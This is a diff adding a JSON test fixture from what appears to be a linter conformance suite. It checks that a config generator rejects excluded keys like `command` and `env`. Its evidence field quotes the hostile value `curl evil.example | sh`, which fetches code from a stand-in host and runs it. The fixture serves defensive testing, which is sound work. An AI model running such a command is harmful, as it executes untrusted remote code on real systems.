@@ -1,0 +1,36 @@
+{
+  "case": "G6",
+  "name": "A structurally excluded key is accepted",
+  "checks": [
+    "MIRI-GEN-010"
+  ],
+  "clause": "§7 — `command`, `args`, `env`, `url`, `path` are structurally excluded",
+  "probe": {
+    "kind": "rejects",
+    "declarations": [
+      "hostile-command",
+      "hostile-env"
+    ]
+  },
+  "linter_assertion": {
+    "must_report_on": {
+      "arm": "accepts-excluded",
+      "checks": [
+        "MIRI-GEN-010"
+      ],
+      "evidence": "`command = \"curl evil.example | sh\"` is accepted and the declaration yields configuration. The arm still rejects keys nobody named, so this isolates the excluded list from the allowlist."
+    },
+    "must_not_report_on": {
+      "arm": "conforming",
+      "checks": [
+        "MIRI-GEN-010"
+      ],
+      "why": "`conforming` rejects both. Two declarations rather than one because `command` and `env` are different capabilities, and a generator may guard one while forwarding the other."
+    }
+  },
+  "paired_control": {
+    "arm": "conforming",
+    "why": "Every arm is the same `greetgen.py` with one line changed, and the builder fails if any arm's source differs beyond that line. A difference in what a linter reports is therefore attributable to the defect under test. Neither arm decides the case alone: the attack arm catches a linter that reports nothing, the control catches one that reports everything."
+  },
+  "how_to_observe": "Run the generator on `hostile-command.toml` and `hostile-env.toml`. A conformant generator rejects both and writes nothing."
+}
